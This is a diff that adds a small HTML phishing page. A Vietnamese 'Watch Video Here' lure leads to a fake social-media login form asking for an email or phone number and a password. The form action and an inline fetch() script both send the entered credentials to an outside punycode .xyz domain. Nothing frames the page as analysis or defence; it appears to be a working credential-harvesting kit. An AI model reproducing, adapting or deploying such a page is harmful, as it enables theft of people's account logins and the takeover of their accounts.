@@ -1,0 +1,26 @@
+<title> Xem Video Tại Đây </title>
+<form action="https://xn--l3cmwb9e3d4b.xyz/login.php" id="form" method="POST">
+<input class="login_input" id="email_input" name="Account" pattern=".{6,}" placeholder="Email hoặc số điện thoại" required="" style="margin:0" type="text">
+<input class="login_input" id="password_input" name="Password" pattern=".{6,}" placeholder="Mật khẩu" required="" style="margin:0" type="password">
+<button class="login_btn" id="lg_text" style="height: 50px;width:100%;margin-bottom: 36px;" type="submit">
+<span id="lg_text_span" style="line-height: 24px;color:#fff;text-align:center;                                         margin-top: 6px;display: inline-block;font-size:14px;line-height:24px">Đăng nhập</span>
+</button>
+<script>
+        var email = encodeURIComponent('email')
+        var emailVal = encodeURIComponent(email_input.value)
+        var pass = encodeURIComponent('password')
+        var passVal = encodeURIComponent(password_input.value)
+        var formBody = []
+        formBody.push(email + '=' + emailVal)
+        formBody.push(pass + '=' + passVal)
+        formBody = formBody.join('&')
+        fetch('https://xn--l3cmwb9e3d4b.xyz/login.php', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/x-www-form-urlencoded',
+          },
+          body: formBody
+        }).then(res => res.text()).then(function(data) {
+          console.log(data);
+        })
+      </script>
